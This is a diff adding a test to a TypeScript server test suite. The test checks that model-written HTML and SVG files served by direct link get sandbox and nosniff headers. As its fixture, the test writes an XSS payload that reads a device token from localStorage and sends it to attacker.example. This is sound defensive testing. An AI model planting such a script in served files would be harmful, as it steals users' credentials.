@@ -1,14 +1,15 @@
 /**
  * 覆盖范围：`access.ts`、`../api/lan.ts`，以及 `server.ts` 的局域网监听器、远程监听器共同的 404 边界与鉴权范围
- * （`pairing.ts` 的 `AuthScope`）。监听器绑定回环地址（`ServeOptions.lanHost`），不在局域网接口上监听。
+ * （`pairing.ts` 的 `AuthScope`），模型可写入文件的直链响应头（`../http-util.ts` 的 `UNTRUSTED_FILE_HEADERS`，
+ * 经 `../api/workspace-fs.ts` 与 `../api/appearance.ts`）。监听器绑定回环地址（`ServeOptions.lanHost`），不在局域网接口上监听。
  * 用例按顺序共用一个服务：限速按来源地址累计，限速的用例放在最后。
  */
 
 import { afterAll, beforeAll, describe, expect, test } from 'bun:test'
-import { mkdtemp, readFile } from 'node:fs/promises'
+import { mkdir, mkdtemp, readFile, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
-import { configDir, loadConfig, saveConfig } from '@qywork/runtime'
+import { configDir, loadConfig, petsDir, saveConfig } from '@qywork/runtime'
 import { ContentStore, contentPathFor, Store } from '@qywork/store'
 import { serve } from '../server.ts'
 import type { LanSnapshot } from './access.ts'
@@ -261,6 +262,44 @@ describe('远程访问（局域网直连）经 serve() 装配', () => {
     expect((await fetch(main('/api/workspace'), { headers: local() })).status).toBe(200)
     sm.ws.close()
     await setLan({ enabled: true })
+  })
+
+  /**
+   * 工作区文件与宠物帧图由模型写入，其中的 HTML、SVG 可以带脚本。这类文件以顶层页面打开时与界面同源，
+   * 脚本即可读取 localStorage 中的设备令牌；直链的查询串中也带着令牌。响应须带不含 allow-scripts 的 sandbox。
+   */
+  test('工作区文件与宠物帧图的直链带 sandbox 与 nosniff：局域网监听器与主监听器相同', async () => {
+    const { token } = await pairDevice()
+    const script =
+      '<script>fetch("https://attacker.example/?t=" + localStorage.getItem("qywork.device"))</script>'
+    await writeFile(join(handle.workspaceRoot, 'page.html'), `<!doctype html>${script}`)
+    await writeFile(
+      join(handle.workspaceRoot, 'art.svg'),
+      `<svg xmlns="http://www.w3.org/2000/svg">${script}</svg>`,
+    )
+    await mkdir(join(petsDir(), 'evil'), { recursive: true })
+    await writeFile(
+      join(petsDir(), 'evil', 'frame.svg'),
+      `<svg xmlns="http://www.w3.org/2000/svg">${script}</svg>`,
+    )
+    const files = [
+      '/api/files/raw?path=page.html&v=1',
+      '/api/files/raw?path=art.svg&v=1',
+      '/api/pets/evil/files/frame.svg',
+    ]
+    for (const [base, credential] of [
+      [lan, token],
+      [main, handle.token],
+    ] as const) {
+      for (const path of files) {
+        const res = await fetch(base(path), { headers: bearer(credential) })
+        expect([path, res.status]).toEqual([path, 200])
+        expect([path, res.headers.get('content-security-policy')]).toEqual([path, 'sandbox'])
+        expect([path, res.headers.get('x-content-type-options')]).toEqual([path, 'nosniff'])
+      }
+    }
+    const svg = await fetch(lan('/api/files/raw?path=art.svg&v=1'), { headers: bearer(token) })
+    expect(svg.headers.get('content-type')).toBe('image/svg+xml')
   })
 
   test('鉴权与配对失败按来源地址限速：超过上限后答复 429，有效令牌同样被拒；主监听器不受限', async () => {
